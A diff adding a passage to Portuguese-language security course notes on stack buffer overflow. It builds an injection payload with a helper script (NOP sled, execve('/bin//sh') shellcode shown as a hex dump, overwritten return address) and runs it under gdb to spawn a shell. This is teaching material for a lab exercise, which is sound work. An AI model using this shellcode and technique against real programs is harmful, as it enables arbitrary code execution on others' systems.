@@ -620,3 +620,27 @@ Para essa tarefa é possível utilizar o comando `x` do `gdb`, que apresenta o c
 
 No exemplo acima, o comando `x` é seguido da opção `/32x` que indica que deve ser apresentado o conteúdo de 32 endereços no formato hexadecimal a partir do endereço `($rsp - 560)`, onde `$rsp` indica o endereço do topo da pilha.
 Como os bytes `41` representam a sequência de letras `A`, tem-se que o código a ser injetado ficará, nesse exemplo, no endereço de memória `0x7fffffffdd50`.
+
+Utilizando o programa utilitário `injection.py` presente no repositório
+[class-security](https://github.com/jpzm/class-security/).
+
+```console
+term@sec$ ./injection.py 42 50ddffffff7f `objdump -d shell-dc | ./extract.awk` | xxd
+00000000: 9090 4831 c050 682f 2f62 69c7 4424 046e  ..H1.Ph//bi.D$.n
+00000010: 2f73 68b0 3b48 89e7 4831 f648 31d2 0f05  /sh.;H..H1.H1...
+00000020: b03c 4831 ff0f 0590 9090 50dd ffff ff7f  .<H1......P.....
+```
+
+Agora basta reproduzir o comando dentro do *debugger*.
+
+```gdb
+(gdb) run $(./injection.py 520 "50ddffffff7f" `objdump -d shell | ./extract.awk`)
+[...]
+process 9404 is executing new program: /usr/bin/dash
+$ id -u
+[Detaching after vfork from child process 9412]
+1000
+$ exit
+[Inferior 1 (process 9404) exited normally]
+(gdb) 
+```
